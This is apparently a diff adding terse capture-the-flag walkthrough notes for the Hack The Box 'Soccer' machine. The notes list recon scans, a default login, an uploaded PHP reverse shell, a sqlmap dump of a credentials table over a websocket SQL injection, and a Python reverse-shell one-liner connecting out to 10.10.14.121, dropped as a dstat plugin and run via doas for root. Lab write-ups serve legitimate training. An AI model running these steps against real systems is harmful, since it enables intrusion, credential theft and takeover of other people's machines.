@@ -1,0 +1,36 @@
+$ nmap -Sc -Sv -Pn -p- 10.10.11.194
+→ soccer.htb
+
+gobuster dir u- http://soccer.htb/ -w /usr/share/seclists/Discovery/Web-Content/directory-list-1.0.txt -t 50
+→ /tiny
+
+documentation - default credentials: admin/admin@123
+
+php-rev-shell → tiny/upload
+$ nc -lvnp 4554
+www-data$ /etc/hosts
+→ soc-player.soccer.htb
+
+→ sign up
+→ ticket ID
+Websocket - Payload, blind SQL Injection
+
+$python3 exploit.py
+$ sqlmap -u “http://localhost:8081/?id="
+$ sqlmap -u “http://localhost:8081/?id=" --current-db
+$ sqlmap -u “http://localhost:8081/?id=" -D soccer_db --tables
+$ sqlmap -u "http://localhost:8081/?id=" -D soccer_db -T accounts --dump 
+
+user: player
+pass: PlayerOftheMatch2022
+→ SSH
+
+$ nc -nvlp 4554
+
+$ touch dstat_kevgo.py
+
+dstat_kevgo.py:
+import socket,os,pty;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("10.10.14.121",4554));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);pty.spawn("/bin/sh")
+
+player$ cp dstat_kevgo.py /usr/local/share/dstat/
+player$ doas -u root /usr/bin/dstat --kevgo
